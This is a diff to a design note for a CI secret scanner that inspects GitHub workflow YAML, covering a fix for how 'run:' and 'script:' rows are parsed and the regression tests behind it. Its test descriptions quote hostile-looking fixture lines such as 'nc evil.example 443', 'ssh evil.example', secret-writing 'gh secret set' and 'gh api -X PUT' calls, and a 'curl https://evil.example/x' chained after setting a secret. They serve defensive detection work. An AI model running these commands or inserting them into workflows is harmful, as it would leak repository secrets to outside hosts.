@@ -32,6 +32,12 @@ lost a carried call at that line. Closes #5965.
   scan cannot tell script text from YAML.
 - Inside a `run`/`script` block, `isCodeRow` skips the metadata-key check, so an
   `id:` or `name:` property line is code.
+- A row keyed `run:` or `script:` is always read by its value, inside a
+  `run`/`script` block too. A heredoc line that writes a workflow, such as
+  `run: gh secret set FOO --body x`, has `gh` as its command word, not `run:`.
+  `shellBodyOf` strips that key before it returns a block line whole. So the
+  secret-write, network-tool, secrets-REST and `setsSecretOn`/`quoteRow` checks
+  read such a row exactly as the base did.
 
 ### Undiscoverable Facts
 
@@ -47,7 +53,7 @@ lost a carried call at that line. Closes #5965.
 ```mermaid
 flowchart TD
     R[new-side row] --> O{nearest visible opener}
-    O -->|run: or script:| S["shell: every line is code<br/>(key-shaped too), opens no nested block"]
+    O -->|run: or script:| S["shell: every line is code<br/>(key-shaped too), opens no nested block;<br/>a run:/script: row is read by its value"]
     O -->|other key's block| V[key-less row is not shell]
     O -->|none visible| U["key-less row is shell (fail closed)<br/>key-shaped row is a YAML key"]
     S --> J[host / call / secret-write rules judge the row]
@@ -55,15 +61,22 @@ flowchart TD
 
 - Regression tests in `worker/deno/tests/fleet_review_secret_scan_test.ts`.
   Against the base `lib/fleet_review_secret_scan.ts`, the three "fires" tests
-  fail (`FAILED | 150 passed | 3 failed`). At head the file passes with the
-  Issue #5863 docs test (`ok | 159 passed | 0 failed`).
+  fail (`FAILED | 151 passed | 3 failed`). At head the file passes with the
+  Issue #5863 docs test (`ok | 160 passed | 0 failed`).
+- The "run- or script-keyed line" test passes on the base module and fails on
+  commit `ba931ab4d` (this branch before the fix), which read `run:` as the
+  command word. I ran the base, `ba931ab4d` and this head side by side on each
+  of its 8 rows. The base and this head agree on every row. `ba931ab4d` lost 6
+  findings, flagged a GET read as a secret write, and quoted a secret-setting
+  row's literal value.
 - Corpus run: I scanned all 16 `.github/workflows` and `.github/actions` YAML
   files in this repository as all-added diffs with the base and the head scan.
   - Both runs gave the same 4 findings: the existing `curl` rows in
     `validate-scripts.yml`, flagged because no literal host could be read.
   - The head adds no new finding, so there are 0 new false positives and 0 lost
     findings.
-  - The test file's fixtures, all 153 tests in that file, are the look-alike
+  - I re-ran it after the `run:`/`script:` key fix: still 4 findings on both.
+  - The test file's fixtures, all 154 tests in that file, are the look-alike
     corpus, and they pass at head.
 - Issue numbers in the diff: #5965 (this issue), and #5863 (already cited in the
   module) for "Agent rules and audit checks from the HashiCorp CI compromise".
@@ -94,8 +107,20 @@ flowchart TD
     - a package-host (`api.github.com`) property line inside a script block.
     - Passes on base as well. It guards the key-column rule: with the row's dash
       column used as the opener indent, the sibling `env:` value would fire.
+  - **"a run- or script-keyed line inside a run block is read by its value"**:
+    under a visible `- run: |` heredoc,
+    - `run: gh secret set FOO --body x`,
+      `- run: gh api -X PUT repos/o/r/actions/secrets/FOO` and
+      `script: gh secret set FOO --org acme` report a secret write;
+    - `- run: nc evil.example 443`, `run: ssh evil.example` and
+      `run: wget "$TARGET"` report a non-package host;
+    - a default-GET `run: curl https://api.github.com/…/actions/secrets/FOO`
+      stays silent;
+    - `run: gh secret set FOO --body <literal> && curl https://evil.example/x`
+      is flagged without its literal in any finding.
+    - Passes on base; fails on commit `ba931ab4d` (this branch before the fix).
 - No existing test was edited or removed. The whole file and
-  `worker/deno/tests/secret_exposure_rules_5863_docs_test.ts` pass at head (159
+  `worker/deno/tests/secret_exposure_rules_5863_docs_test.ts` pass at head (160
   passed, 0 failed).
 - `deno fmt --check`, `deno lint` and `deno check` are clean on the changed lib
   and test file. markdownlint is clean on the two edited Markdown files.
